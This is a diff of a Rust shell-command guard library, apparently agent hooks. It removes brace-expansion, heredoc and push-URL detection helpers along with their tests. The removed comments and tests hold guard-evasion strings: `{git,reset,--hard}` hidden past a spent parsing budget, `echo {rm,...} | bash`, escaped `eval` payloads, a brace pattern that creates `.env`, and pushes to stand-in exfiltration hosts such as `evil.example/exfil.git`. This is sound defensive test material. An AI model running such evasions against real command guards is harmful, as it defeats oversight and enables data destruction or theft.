@@ -8,6 +8,7 @@ use std::borrow::Cow;
 use std::process::Command;
 use std::sync::LazyLock;
 
+pub mod ast;
 mod static_subst;
 pub use static_subst::{evaluated_static_substitutions, names_command_by_unknown_substitution};
 
@@ -1250,14 +1251,6 @@ fn mark_glued_hash_unread() {
     GLUED_HASH_UNREAD.with(|unread| unread.set(true));
 }
 
-/// Whether a reading on this thread met a `#` glued to a paren inside a
-/// double-quoted `"$(…)"` since the last [`reset_command_unread`]
-/// ([`mark_glued_hash_unread`]). A fail-closed guard refuses such a command
-/// with its own message.
-pub fn glued_hash_unread() -> bool {
-    GLUED_HASH_UNREAD.with(std::cell::Cell::get)
-}
-
 /// Record that a reading of the command on this thread left part of it
 /// unread: the call's or thread's [`BraceBudget`] was spent, so a word bash
 /// brace-expands was left whole and every later one would be too, or the
@@ -1269,24 +1262,6 @@ fn mark_command_unread() {
 
 fn mark_brace_word_left_whole() {
     BRACE_WORD_LEFT_WHOLE.with(|whole| whole.set(true));
-}
-
-/// Whether a reading on this thread left part of a command unread since the
-/// last [`reset_command_unread`] (cameronsjo/cadence-hooks#1279). A guard
-/// that refuses what it cannot read refuses then: padding a command until the
-/// budget was spent left `{git,reset,--hard}` whole, so it ran past every
-/// guard.
-pub fn command_unread() -> bool {
-    COMMAND_UNREAD.with(std::cell::Cell::get)
-}
-
-/// Whether a reading on this thread left one brace word whole for its own
-/// bound since the last [`reset_command_unread`], the budget intact. Whether
-/// that word can hide what runs is [`unexpanded_word_may_hide_a_command`]'s
-/// question: `touch file{1..5000}.txt` cannot, `bash -c '{rm,x,{1..5000}}'`
-/// can.
-pub fn brace_word_left_whole() -> bool {
-    BRACE_WORD_LEFT_WHOLE.with(std::cell::Cell::get)
 }
 
 /// Clear [`command_unread`], [`brace_word_left_whole`], [`glued_hash_unread`]
@@ -1646,218 +1621,6 @@ pub fn brace_expansion_overflows(command: &str) -> bool {
     })
 }
 
-/// Commands whose arguments are data to every guard that refuses an unread
-/// command: what they print or skip is never run, read or written as a path
-/// by the command itself. A brace word left whole for its own bound in their
-/// argument list hides nothing ([`unexpanded_word_may_hide_a_command`]).
-pub const UNREAD_INERT_COMMANDS: &[&str] = &["echo", "printf", ":", "true", "false", "for"];
-
-/// [`UNREAD_INERT_COMMANDS`] plus the commands whose operands only name
-/// paths to create. Every refusing guard but the two that judge created
-/// paths (`prevent-secret-writes`: `touch .env`; `guard-runbook-scrub`: a
-/// write into the runbooks directory) passes this list.
-pub const UNREAD_INERT_OR_CREATING_COMMANDS: &[&str] = &[
-    "echo", "printf", ":", "true", "false", "for", "touch", "mkdir",
-];
-
-/// Commands that only read a pipe as data, so an inert command's output piped
-/// to them stays data.
-const UNREAD_DATA_SINKS: &[&str] = &[
-    "wc", "head", "tail", "sort", "uniq", "cut", "tr", "grep", "less", "more", "cat", "column",
-    "nl", "tac", "paste", "fold", "tee",
-];
-
-/// Commands a heredoc body only feeds as data or as a program in another
-/// language — never as a shell script ([`heredoc_bodies_a_shell_may_run`]).
-const HEREDOC_DATA_READERS: &[&str] = &[
-    "cat",
-    "tee",
-    "curl",
-    "wget",
-    "python",
-    "python3",
-    "node",
-    "ruby",
-    "perl",
-    "php",
-    "jq",
-    "yq",
-    "git",
-    "gh",
-    "wc",
-    "grep",
-    "rg",
-    "sort",
-    "uniq",
-    "head",
-    "tail",
-    "base64",
-    "sed",
-    "awk",
-    "psql",
-    "sqlite3",
-    "mysql",
-    "kubectl",
-    "cut",
-    "tr",
-    "diff",
-    "patch",
-    "less",
-    "more",
-    "column",
-    "envsubst",
-    "openssl",
-    "gpg",
-    "read",
-    "mapfile",
-    "readarray",
-    ":",
-    "true",
-];
-
-/// Reserved words that may open a segment ahead of its command word.
-const SEGMENT_LEADING_WORDS: &[&str] = &[
-    "{", "}", "(", ")", "((", "!", "do", "then", "else", "elif", "if", "while", "until", "time",
-];
-
-/// Can a brace word some reading left whole for its own bound
-/// ([`brace_word_left_whole`]) hide what `command` runs, reads or writes from
-/// a guard that judges the readings? (cameronsjo/cadence-hooks#1279, round 3.)
-///
-/// Bash runs `for i in {1..5000}`, `printf '%s\n' {a..z}{a..z}{a..z} | wc -l`
-/// and a heredoc body holding minified JSON harmlessly, and refusing them
-/// blocked routine commands; a lone word too big to expand in the argument
-/// list of a fixed, inert command cannot hide anything, because no guard
-/// judges what that list expands to. So `false` only when every place an
-/// expanding brace word may sit is such a list (`inert` names the commands)
-/// or a heredoc body no shell runs. Everything else answers `true`:
-///
-/// - a segment whose command is not in `inert`, or whose command word is not
-///   a fixed literal (`$x`, `{rm,x}`), or that runs a substitution;
-/// - an inert command whose output is piped to anything but a pure data sink
-///   (`echo {…} | bash`, `| xargs rm`), or a `printf -v`;
-/// - a heredoc body a shell may run ([`heredoc_bodies_a_shell_may_run`]);
-/// - in any of that text, quote-blind: a `{` (not opening `${`) with a `,` or
-///   `..` after it and a `}` after that, more than [`MAX_BRACE_GROUPS`] `{`,
-///   or a `$'…'` that may spell one. Quotes are ignored so a word inside
-///   `bash -c '…'` or `eval "…"` counts.
-pub fn unexpanded_word_may_hide_a_command(command: &str, inert: &[&str]) -> bool {
-    let segments = split_segments_with_ops(command);
-    let mut residual = String::new();
-    for body in heredoc_bodies_a_shell_may_run(command) {
-        residual.push_str(&body);
-        residual.push('\n');
-    }
-    let words: Vec<Vec<String>> = segments
-        .iter()
-        .map(|(segment, _)| {
-            raw_words(segment)
-                .into_iter()
-                .map(|(text, _)| text)
-                .collect()
-        })
-        .collect();
-    // Whether each segment's output reaches only pure data sinks: one pass
-    // from the end, so a long pipeline costs one read per segment.
-    let mut to_data = vec![true; segments.len()];
-    for at in (0..segments.len().saturating_sub(1)).rev() {
-        let next = &segments[at + 1].0;
-        to_data[at] = segments[at].1 != Some("|")
-            || (!runs_a_substitution(next)
-                && words[at + 1]
-                    .first()
-                    .is_some_and(|word| UNREAD_DATA_SINKS.contains(&word.as_str()))
-                && to_data[at + 1]);
-    }
-    for (at, (segment, _)) in segments.iter().enumerate() {
-        let mut rest = words[at].iter().skip_while(|word| {
-            SEGMENT_LEADING_WORDS.contains(&word.as_str()) || is_plain_assignment(word)
-        });
-        let Some(command_word) = rest.next() else {
-            residual.push_str(segment);
-            residual.push('\n');
-            continue;
-        };
-        if command_word.contains(['$', '`', '{', '}', '*', '?', '[', '\\', '\'', '"']) {
-            return true;
-        }
-        let inert_here = inert.contains(&command_word.as_str())
-            && !(command_word == "printf" && rest.any(|word| word.starts_with("-v")))
-            && !runs_a_substitution(segment)
-            && to_data[at];
-        if !inert_here {
-            residual.push_str(segment);
-            residual.push('\n');
-        }
-    }
-    may_spell_a_brace_expansion(&residual)
-}
-
-/// Quote-blind: does `segment` hold a command or process substitution?
-fn runs_a_substitution(segment: &str) -> bool {
-    segment.contains('`') || ["$(", "<(", ">("].iter().any(|open| segment.contains(open))
-}
-
-/// `NAME=value` with no substitution in it — a prefix assignment that runs
-/// nothing.
-fn is_plain_assignment(word: &str) -> bool {
-    word.split_once('=').is_some_and(|(name, value)| {
-        !name.is_empty()
-            && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
-            && !name.starts_with(|c: char| c.is_ascii_digit())
-            && !value.contains(['`', '{'])
-            && !value.contains("$(")
-    })
-}
-
-/// Quote-blind: could some word in `text`, at any quoting level, brace-expand?
-/// One linear pass — the residual can be the whole command.
-fn may_spell_a_brace_expansion(text: &str) -> bool {
-    if text.contains("$'") {
-        return true;
-    }
-    let mut opens = 0usize;
-    let (mut open, mut separated) = (false, false);
-    let mut previous = '\0';
-    let mut chars = text.chars().peekable();
-    while let Some(c) = chars.next() {
-        match c {
-            '{' if previous != '$' => {
-                opens += 1;
-                open = true;
-            }
-            ',' if open => separated = true,
-            '.' if open && chars.peek() == Some(&'.') => separated = true,
-            '}' if separated => return true,
-            _ => {}
-        }
-        previous = c;
-    }
-    opens > MAX_BRACE_GROUPS
-}
-
-/// Bodies of the heredocs in `command` a shell may run as a script: the body
-/// of a line [`shell_fed_heredoc_bodies`] counts as shell-fed, and of every
-/// line any of whose commands is not in [`HEREDOC_DATA_READERS`] (`ssh host
-/// <<EOF`, `xargs <<EOF`). `cat > data.json <<'EOF'` and `python3 - <<'PY'`
-/// bodies are data.
-fn heredoc_bodies_a_shell_may_run(command: &str) -> Vec<String> {
-    heredoc_bodies_where(command, |line| {
-        shell_fed_line(line)
-            || split_segments(line).iter().any(|segment| {
-                let words = raw_words(segment);
-                let word = words
-                    .iter()
-                    .map(|(text, _)| text.as_str())
-                    .find(|word| {
-                        !SEGMENT_LEADING_WORDS.contains(word) && !is_plain_assignment(word)
-                    })
-                    .unwrap_or("");
-                !HEREDOC_DATA_READERS.contains(&command_word(word).as_ref())
-            })
-    })
-}
-
 /// Does `line` hand a heredoc (or its pipe) to a shell's stdin?
 fn shell_fed_line(line: &str) -> bool {
     static SHELL_FED: LazyLock<Regex> = LazyLock::new(|| {
@@ -2075,8 +1838,7 @@ pub fn basename(token: &str) -> &str {
 /// common already-lowercase verb costs no allocation.
 ///
 /// **The one place the verb fold is spelled**, shared by [`command_word`] and
-/// by the one guard that still keeps a deliberately divergent local command
-/// word (`warn_going_public`, which is basename-only). The delete guard
+/// by guards that need it without the rest of [`command_word`]. The delete guard
 /// removed in cadence-ecosystem#582 used to be the second, repeating the
 /// backslash strip; its shadow was a measured miss (`r\m` passed the guard)
 /// before it was fixed to use [`command_word`] instead
@@ -2105,7 +1867,7 @@ pub fn fold_verb(word: &str) -> Cow<'_, str> {
 /// their only purpose; this walks byte windows instead.
 ///
 /// It earns its place by being the fix for a measured defect rather than a
-/// tidiness: `guard_gh_write`, `guard_gh_dangerous`, and `warn_going_public`
+/// tidiness: `guard_gh_write` and `guard_gh_dangerous`
 /// each opened with a lowercase-only `contains("gh")`, which returned Allow on
 /// `GH pr create` **before** their case-folded verb patterns could run — so the
 /// folds read as correct in unit tests while the built binary still allowed the
@@ -2923,29 +2685,6 @@ fn unquoted_word_len(text: &str) -> Option<usize> {
     Some(i.min(text.len()))
 }
 
-/// Whether `command` holds `${` followed by a blank, a newline or `|`
-/// anywhere, quoted or not. In bash 5.3 that opens a command substitution
-/// (`${ cmd; }`, `${| cmd; }`), where comments and heredocs start; every
-/// reader here takes `${` for a parameter expansion, where they do not, so a
-/// quote in its comment hid the lines after it from every guard
-/// (cameronsjo/cadence-hooks#1405 security review, I3). No other shell or
-/// expansion accepts that spelling, so it is refused, not read. Quoting is
-/// ignored on purpose: a misread quote must not hide one.
-pub fn has_bash_funsub(command: &str) -> bool {
-    command
-        .as_bytes()
-        .windows(3)
-        .any(|w| w[0] == b'$' && w[1] == b'{' && matches!(w[2], b' ' | b'\t' | b'\n' | b'|'))
-}
-
-/// Whether a reading on this thread met a function header only
-/// [`loose_function_header_len`] could read since the last
-/// [`reset_command_unread`]. A fail-closed guard refuses such a command with
-/// its own message.
-pub fn function_header_unread() -> bool {
-    FUNCTION_HEADER_UNREAD.with(std::cell::Cell::get)
-}
-
 /// The header of a function definition, in all three spellings. The body's
 /// opening `{` is left for [`strip_group_tokens`] on the next pass.
 fn strip_function_header(tokens: &[String]) -> &[String] {
@@ -3216,44 +2955,12 @@ pub fn is_polish_ship_anchor_for_origin(command: &str, origin: Option<&str>) -> 
     polish_ship_anchor_for_origin(command, origin).is_some()
 }
 
-/// Which anchor `command` trips — `"create"`, `"ready"`, or `"merge"` — or
-/// `None` when it is not a ship.
-///
-/// The kind is recorded on every `polish_nudges.jsonl` row so the ledger stays
-/// interpretable now that one branch can trip two anchors: a draft-first branch
-/// fires at `gh pr ready` and again at `gh pr merge`. Without the kind those two
-/// rows are indistinguishable from two genuine ships of the same branch, and the
-/// double-count is *directionally biased* — a merge-time row is more likely to
-/// carry `markerPresent: true`, because a polish may have happened in between,
-/// so a naive rate reads better than reality (security review, #325). Anything
-/// measuring adherence should dedup on `(repo, branch)` or split by this field.
-pub fn polish_ship_anchor(command: &str) -> Option<&'static str> {
-    polish_ship_anchor_for_origin(command, None)
-}
-
 /// Origin-aware form of [`polish_ship_anchor`] — see
 /// [`is_polish_ship_anchor_for_origin`].
 pub fn polish_ship_anchor_for_origin(command: &str, origin: Option<&str>) -> Option<&'static str> {
     command_segments(command)
         .iter()
         .find_map(|segment| segment_ship_anchor(segment, origin))
-}
-
-/// Whether `command` contains a `gh pr merge` segment that would anchor
-/// **once its repo override is checked against the origin remote** —
-/// everything about it looks like a same-repo merge except the retarget
-/// itself (cadence-hooks#881). Callers use this to decide whether the `git
-/// remote get-url origin` spawn is worth paying for: a command this returns
-/// `None` for can never become an anchor no matter what origin resolves to.
-///
-/// `None` covers every case where origin cannot change the answer: no `gh pr
-/// merge` segment at all, a segment that already anchors without origin (a
-/// bare, non-retargeted merge — [`is_polish_ship_anchor`] already says yes),
-/// a `GH_HOST=` override (never own-repo-eligible regardless of origin), a
-/// merge naming a PR/branch/number operand, or a retargeted merge with no
-/// resolvable repo values at all.
-pub fn merge_anchor_repo_targets(command: &str) -> Option<Vec<String>> {
-    merge_anchor_repo_targets_in(&command_segments(command))
 }
 
 /// [`merge_anchor_repo_targets`] over segments the caller already holds from
@@ -5311,68 +5018,6 @@ pub fn repo_from_url(url: &str) -> Option<String> {
     host_and_repo_from_url(url).map(|(_, repo)| repo)
 }
 
-/// Is this token a URL `git push` would contact — regardless of whether its
-/// owner can be determined?
-///
-/// [`host_and_repo_from_url`] answers a different question. It is an
-/// *ownership* parser: it must yield `owner/repo` to compare against an
-/// allowlist, so it returns `None` for a single-path-segment URL like
-/// `https://evil.example/exfil.git` — the ordinary shape for a self-hosted
-/// forge or a bare repo served over HTTP. A caller that reads that `None` as
-/// "not a URL" conflates two opposite situations: **a target git will reject
-/// itself** (a refspec, a typo'd remote name), where falling back to the
-/// tracking remote is correct because nothing gets pushed anywhere, and **a
-/// target git will happily push to**, where the fallback validates a different
-/// destination than the one git contacts (cadence-hooks#557).
-///
-/// So this answers only the shape question, and the caller decides ownership
-/// separately. It mirrors [`host_and_repo_from_url`]'s shape logic — scheme
-/// with a non-empty host, or the SCP form `host:path` with a path that does not
-/// start with `/` — minus the requirement that the path split into two
-/// segments.
-///
-/// **The SCP arm additionally requires the right side to look like a repo, or
-/// the left side to look like a host** — a `.git` path, a `user@`, or a dot.
-/// Accepting every `a:b` would make each colon-separated refspec URL-shaped,
-/// and `git push HEAD:main` — a token git rejects on its own — would start
-/// blocking where it used to take the tracking-remote fallback. A false block
-/// on a refspec is exactly the friction this parser exists to avoid spending.
-/// The `.git` arm is what keeps a **dotless** internal host in view:
-/// `git push exfilbox:loot.git main` reaches a host resolvable through
-/// `/etc/hosts`, a DNS search domain, or an SSH `Host` alias, and requiring a
-/// dot alone would have let exactly the single-segment shape #557 is about
-/// take the fallback.
-pub fn looks_like_push_url(candidate: &str) -> bool {
-    let trimmed = candidate.trim();
-
-    if let Some((scheme, after_scheme)) = trimmed.split_once("://") {
-        // `file://` is host-less by construction, and git pushes to it happily
-        // — so an empty host is a valid shape there, not a parse failure. A
-        // scheme-bearing URL cannot be mistaken for a local path operand, so
-        // this costs nothing that a bare path (`/srv/backup.git`) does not
-        // still keep: that stays non-URL-shaped and keeps the fallback.
-        if scheme.eq_ignore_ascii_case("file") {
-            return true;
-        }
-        let host_part = after_scheme.split('/').next().unwrap_or(after_scheme);
-        // Strip credentials (`user@host`, `token:x-oauth@host`) and port, the
-        // same order `host_and_repo_from_url` strips them.
-        let host = host_part.rsplit('@').next().unwrap_or(host_part);
-        let host = host.split(':').next().unwrap_or(host);
-        return !host.is_empty();
-    }
-
-    let Some((before_colon, after_colon)) = trimmed.split_once(':') else {
-        return false;
-    };
-    // A leading `/` after the colon is a port or an absolute path, not SCP.
-    if after_colon.is_empty() || after_colon.starts_with('/') {
-        return false;
-    }
-    let host = before_colon.rsplit('@').next().unwrap_or(before_colon);
-    before_colon.contains('@') || host.contains('.') || after_colon.ends_with(".git")
-}
-
 /// Outcome of a wall-clock-bounded subprocess run.
 ///
 /// The split exists so fail-closed guard arms can tell "git answered badly"
@@ -5725,27 +5370,12 @@ fn kill_process_group(child: &std::process::Child) {
 #[cfg(not(unix))]
 fn kill_process_group(_child: &std::process::Child) {}
 
-thread_local! {
-    static GIT_SPAWNS: std::cell::Cell<usize> = const { std::cell::Cell::new(0) };
-}
-
-/// How many git spawns this thread has attempted through [`run_git_bounded`]
-/// (including ones the shared deadline skipped). Test support, public only
-/// because guard crates' tests call it. Lets a test pin "judged with N probes" without
-/// timing it: a wall-clock bound on a flood fails on a loaded runner with the
-/// guard behaving correctly (cadence-hooks#1228).
-pub fn git_spawn_count() -> usize {
-    GIT_SPAWNS.with(std::cell::Cell::get)
-}
-
 /// Run a prepared git command bounded by the process deadline
 /// ([`crate::deadline`]): armed hook paths share one budget across spawns
 /// (a pre-exhausted budget skips the spawn entirely), unarmed CLI paths cap
 /// each spawn individually, and a disabled deadline runs unbounded.
 pub fn run_git_bounded(cmd: &mut Command) -> GitSpawn {
     use crate::deadline::{self, BudgetState};
-
-    GIT_SPAWNS.with(|n| n.set(n.get() + 1));
 
     let timeout = match deadline::state() {
         BudgetState::Disabled => {
@@ -14342,41 +13972,6 @@ fn push_arguments(segment: &str) -> Option<Vec<String>> {
     Some(rest.to_vec())
 }
 
-/// How many `git push` segments [`git_push_segments`] lists, less the copies
-/// the [`strip_comments_as_written`] reading adds: the larger of the count
-/// in the other two readings, listed together as before, and the count in
-/// that reading alone.
-///
-/// [`git_push_segments`] reads every reading of a span bash and zsh read
-/// apart in one list, and that reading repeats the whole command, so every
-/// push in such a command is listed in it a second time. A caller that
-/// counts pushes, rather than judging each one, counts that reading on its
-/// own: a push it shares with the others is not a second push
-/// (cameronsjo/cadence-hooks#1393 review).
-pub fn git_push_count(command: &str) -> usize {
-    let pushes = |segments: &[(String, Option<&'static str>)]| {
-        segments
-            .iter()
-            .filter(|(segment, _)| push_arguments(segment).is_some())
-            .count()
-    };
-    let original = command;
-    let command = strip_heredoc_bodies(command);
-    let readings = strip_comments_reading_whole(&command, false);
-    let mut listed = Vec::new();
-    for text in
-        std::iter::once(readings.stripped.as_str()).chain(readings.originals.iter().copied())
-    {
-        split_piece_into(text, false, &mut listed);
-    }
-    let written = as_written_reading(original, &readings).map_or(0, |text| {
-        let mut segments = Vec::new();
-        split_text_into(&text, false, &mut segments);
-        pushes(&segments)
-    });
-    pushes(&listed).max(written)
-}
-
 /// Token-slice form of [`shell_c_argument`], so a caller that has already
 /// tokenized (and, in the guard's case, stripped transparent prefixes) can
 /// detect a wrapper without re-tokenizing.
@@ -16213,16 +15808,6 @@ fn filter_branch_scripts(args: &[String]) -> Vec<String> {
     out
 }
 
-/// Whether any command `command` runs, at any nesting [`command_segments`]
-/// reaches, is a git invocation that runs a command of its own
-/// ([`git_exec`]). For a guard's cheap prefilter: `git rebase -x "$CMD"` can
-/// push with no `push` anywhere in its text (cameronsjo/cadence-hooks#1226).
-pub fn runs_a_git_exec(command: &str) -> bool {
-    command_segments(command)
-        .iter()
-        .any(|segment| git_exec(&executable_script_tokens(segment)).is_some())
-}
-
 /// Whether `script` runs a command whose name is an expansion — `$CMD`,
 /// `"$(cat cmd)"`, a backtick — so no reading of the text can say what runs.
 /// Asked of a script a git subcommand runs ([`git_exec`]): the push walk
@@ -16975,11 +16560,6 @@ fn tmux_command_script(command: &[String]) -> Option<String> {
     }
 }
 
-/// Regex pattern for detecting shell loops (`for ... in` / `while ... do`).
-pub static LOOP_PATTERN: LazyLock<Regex> = LazyLock::new(|| {
-    Regex::new(r"\bfor\s+\w+\s+in\b|\bwhile\b.*;\s*do\b").expect("pattern should compile")
-});
-
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -17189,121 +16769,6 @@ mod tests {
         assert!(!brace_expansion_overflows(&format!(
             "cat > x.json <<'EOF'\n{json}\nEOF"
         )));
-    }
-
-    #[test]
-    fn a_word_past_its_own_bound_spends_nothing_and_the_words_after_it_are_read() {
-        // cameronsjo/cadence-hooks#1279 round 3 (I2): a lone word past
-        // MAX_BRACE_WORDS or MAX_BRACE_GROUPS is recorded, not read as a
-        // spent budget, and the words after it still expand and are judged.
-        for (command, tail) in [
-            (": {1..5000}; {git,reset,--hard}", "reset"),
-            (": {1..100000} {cp,d,.env}", ".env"),
-            (
-                &format!(": {} {{rm,note.md}}", "{a,b}".repeat(65)),
-                "note.md",
-            ),
-        ] {
-            let command = command.to_string();
-            let (tokens, whole, unread) = std::thread::spawn(move || {
-                reset_command_unread();
-                let tokens = tokenize(&command);
-                (tokens, brace_word_left_whole(), command_unread())
-            })
-            .join()
-            .expect("no panic");
-            assert!(tokens.iter().any(|t| t == tail), "{tokens:?}");
-            assert!(whole && !unread, "{tokens:?}");
-        }
-        // A spent budget still marks the command unread.
-        let unread = std::thread::spawn(|| {
-            reset_command_unread();
-            let _ = tokenize(&"{1..4096} ".repeat(200));
-            command_unread()
-        })
-        .join()
-        .expect("no panic");
-        assert!(unread);
-    }
-
-    #[test]
-    fn a_lone_unexpanded_word_hides_a_command_only_outside_inert_argument_lists() {
-        // cameronsjo/cadence-hooks#1279 round 3 (I1, I2).
-        let json = format!(
-            "[{}]",
-            (0..40)
-                .map(|i| format!(r#"{{"id":{i},"tags":["a","b"],"m":{{"x":1,"y":2}}}}"#))
-                .collect::<Vec<_>>()
-                .join(",")
-        );
-        let inert = UNREAD_INERT_OR_CREATING_COMMANDS;
-        for (command, hides) in [
-            // Inert argument lists and heredoc bodies no shell runs.
-            ("for i in {1..5000}; do echo $i; done", false),
-            ("touch file{1..5000}.txt", false),
-            ("echo {1..100000} | wc -w", false),
-            (
-                r"printf '%s\n' {a..z}{a..z}{a..z} | sort | uniq -c | head",
-                false,
-            ),
-            ("echo {1..5000} | tee out.txt", false),
-            ("echo {1..5000} > nums.txt", false),
-            ("{ echo {1..5000}; }", false),
-            ("if true; then echo {1..5000}; fi", false),
-            ("X=1 time echo {1..5000}", false),
-            (&format!("cat <<'EOF' > data.json\n{json}\nEOF"), false),
-            (
-                &format!("curl -d @- https://e.x <<'EOF'\n{json}\nEOF"),
-                false,
-            ),
-            (&format!("python3 - <<'PY'\nd = {json}\nPY"), false),
-            (
-                "git commit -F - <<'EOF'\nfeat: support {1..5000} ranges\nEOF",
-                false,
-            ),
-            ("cat <<EOF\n{1..100000}\nEOF", false),
-            // Command position, a wrapper's script, a shell-fed body, a
-            // non-literal command word, output a shell or xargs runs.
-            (": {1..5000}; {git,reset,--hard}", true),
-            ("{rm,note.md,{1..5000}}", true),
-            ("git {reset,--hard,{1..5000}}", true),
-            ("rm {note.md,{1..5000}}", true),
-            ("bash -c 'echo {1..5000}'", true),
-            (
-                "echo {1..5000}; bash -c '{git,reset,--hard,{1..5000}}'",
-                true,
-            ),
-            ("echo {1..5000}; eval \"{rm,x,{1..5000}}\"", true),
-            (r": {1..5000}; eval $'\x7brm,x,\x7b1..5000\x7d\x7d'", true),
-            ("echo {1..5000}; x='{rm,x,{1..5000}}'; eval $x", true),
-            ("bash <<'EOF'\necho {1..5000}\nEOF", true),
-            ("cat <<'EOF' | bash\n{rm,note.md,{1..5000}}\nEOF", true),
-            ("ssh localhost <<'EOF'\n{rm,note.md,{1..5000}}\nEOF", true),
-            ("for x in {rm,note.md,{1..5000}}; do $x; done", true),
-            ("$CMD {1..5000}", true),
-            ("echo {rm,note.md,{1..5000}} | bash", true),
-            ("echo {note.md,{1..5000}} | xargs rm", true),
-            ("echo {rm,x,{1..5000}} | tee >(bash)", true),
-            ("echo $(bash -c '{rm,note.md,{1..5000}}')", true),
-            ("printf -v {GIT_DIR,{1..5000}} x", true),
-            (&format!("echo {}", "{a}".repeat(65)), false),
-            (&format!("cp {} d", "{a}".repeat(65)), true),
-        ] {
-            assert_eq!(
-                unexpanded_word_may_hide_a_command(command, inert),
-                hides,
-                "{command}"
-            );
-        }
-        // A guard that judges created paths: `touch .{a..z}{a..z}{a..z}`
-        // creates `.env`.
-        for command in ["touch .{a..z}{a..z}{a..z}", "mkdir -p {.ssh,{1..5000}}"] {
-            assert!(!unexpanded_word_may_hide_a_command(command, inert));
-            assert!(unexpanded_word_may_hide_a_command(
-                command,
-                UNREAD_INERT_COMMANDS
-            ));
-        }
     }
 
     fn structural_chars(text: &str) -> Vec<(char, bool)> {
@@ -18508,46 +17973,6 @@ mod tests {
     }
 
     #[test]
-    fn gh_aliases_read_as_their_verbs() {
-        // cadence-hooks#996: `new` is `create`'s cobra alias in gh.
-        for (command, want) in [
-            ("gh pr new -t a -b b", Some("create")),
-            ("gh pr new --fill", Some("create")),
-            ("gh pr -R o/r new -t a", Some("create")),
-            ("gh pr --repo=o/r new -H feat/x", Some("create")),
-            ("gh pr new --draft -t a", None),
-            ("gh pr new -d", None),
-            ("gh pr ls", None),
-            ("gh pr co 12", None),
-        ] {
-            assert_eq!(polish_ship_anchor(command), want, "{command:?}");
-        }
-        for (argv, want) in [
-            (&["gh", "pr", "new"][..], &["pr", "create"][..]),
-            (&["gh", "-R", "o/r", "issue", "new"], &["issue", "create"]),
-            (&["gh", "repo", "new", "x"], &["repo", "create"]),
-            (&["gh", "gist", "new"], &["gist", "create"]),
-            (&["gh", "release", "new", "v1"], &["release", "create"]),
-            (&["gh", "secret", "remove", "X"], &["secret", "delete"]),
-            (&["gh", "variable", "remove", "X"], &["variable", "delete"]),
-            (&["gh", "pr", "co", "1"], &["pr", "checkout"]),
-            (&["gh", "issue", "ls"], &["issue", "list"]),
-            // Not an alias in that group: read as written.
-            (&["gh", "label", "new"], &["label", "new"]),
-            (&["gh", "new", "pr"], &["new", "pr"]),
-        ] {
-            let argv: Vec<String> = argv.iter().map(|s| s.to_string()).collect();
-            assert_eq!(gh_command_path(&argv, 2), want, "{argv:?}");
-        }
-        assert_eq!(
-            gh_issue_calls("gh issue new -R o/r -t a")
-                .first()
-                .map(|call| call.subcommand.as_str()),
-            Some("create")
-        );
-    }
-
-    #[test]
     fn is_polish_ship_anchor_matches_ready() {
         // `gh pr ready` leaves draft → the ship moment.
         assert!(is_polish_ship_anchor("gh pr ready 12"));
@@ -19051,30 +18476,6 @@ mod tests {
             "localhost",
             "own/repo"
         ));
-    }
-
-    #[test]
-    fn merge_anchor_repo_targets_scopes_the_origin_spawn() {
-        // #881: callers pay for `git remote get-url origin` only when this
-        // returns `Some` — every shape that origin cannot change the answer
-        // for must return `None`.
-        assert_eq!(merge_anchor_repo_targets("gh pr create --title x"), None);
-        assert_eq!(merge_anchor_repo_targets("gh pr ready 12"), None);
-        // A bare, non-retargeted merge already anchors without origin.
-        assert_eq!(merge_anchor_repo_targets("gh pr merge"), None);
-        // A GH_HOST= override is never own-repo-eligible regardless of origin.
-        assert_eq!(
-            merge_anchor_repo_targets("GH_HOST=example.com gh pr merge -R owner/r"),
-            None
-        );
-        // A merge naming a PR number is disqualified before origin matters.
-        assert_eq!(merge_anchor_repo_targets("gh pr merge -R owner/r 12"), None);
-        // The positive case: a retargeted, otherwise-anchor-shaped merge with
-        // a resolvable target IS origin-dependent.
-        assert_eq!(
-            merge_anchor_repo_targets("gh pr merge -R cameronsjo/cadence-hooks"),
-            Some(vec!["cameronsjo/cadence-hooks".to_string()])
-        );
     }
 
     // --- ship_target / polish_ship_segments_for_origin (cadence-hooks#995) ---
@@ -20470,80 +19871,6 @@ mod tests {
             strip_heredoc_bodies("echo $(( 1 << 2 ))\ncat .env\n2"),
             "echo $(( 1 << 2 ))\ncat .env\n2"
         );
-    }
-
-    #[test]
-    fn a_quote_opened_in_a_kept_span_closes_where_bash_closes_it() {
-        // cameronsjo/cadence-hooks#1393 review: a quote that opens in a span
-        // bash and zsh read apart and closes on a later line. The rewrite
-        // turns the quote into `;` and the original lines are split one at a
-        // time, so in both the closer opens a new quote that hides the next
-        // line. bash reads the glued `#` as a word character, pairs the
-        // quotes across the lines, and runs that line; the third reading
-        // keeps the span as written and splits the whole command at once.
-        let push = "git push --force origin main";
-        for command in [
-            "a=(x)#; echo \"a\nb\"\ngit push --force origin main",
-            "a=(x)#; echo 'a\nb'\ngit push --force origin main",
-            "a=(x)#; echo $'a\nb'\ngit push --force origin main",
-            "( a=(x)#; echo \"a\nb\"\ngit push --force origin main )",
-            "a=(x)#; echo \"a\nb\" # it's\ngit push --force origin main",
-            "a=(x)#; echo \"a\\\nb\"\ngit push --force origin main",
-            "a=(x)#; echo \"a\nb\"; c=(y)#; echo 'c\nd'\ngit push --force origin main",
-            // A `<<` inside that quote opens no heredoc in bash, so the line
-            // after the closer is code, not a heredoc body.
-            "a=(x)#; echo \"a\ncat <<EOF\nb\"\ngit push --force origin main\nEOF",
-            // An `Unresolved` span is code to the end of the input.
-            "(( x <<= 1 ))\necho \"a\nb\"\ngit push --force origin main",
-            "(( x <<= 1 ))\necho 'a\nb'\ngit push --force origin main",
-        ] {
-            let segments = split_segments(command);
-            assert!(
-                segments.iter().any(|s| s.trim_end_matches(" )") == push),
-                "{command:?}: {segments:?}"
-            );
-            assert!(
-                split_segment_readings(command, false)
-                    .iter()
-                    .any(|reading| reading
-                        .iter()
-                        .any(|(s, _)| s.trim_end_matches(" )") == push)),
-                "{command:?}"
-            );
-        }
-        // The third reading is the command with its comments removed and each
-        // kept span as written; a `#` inside the quote is quoted text.
-        let readings = split_segment_readings("a=(x)#; echo \"a\n# b\"\nls # c", false);
-        assert_eq!(
-            readings.last().expect("readings"),
-            &[
-                ("a=(x)#".to_string(), Some(";")),
-                ("echo \"a\n# b\"".to_string(), Some("\n")),
-                ("ls".to_string(), None),
-            ]
-        );
-        assert_eq!(readings.len(), 3);
-        // No kept span, or one the rewrite already reads as written: no third
-        // reading.
-        for command in [
-            "git status # it's",
-            "cd x; echo 'a'",
-            "(( y = 1 << 2 ))",
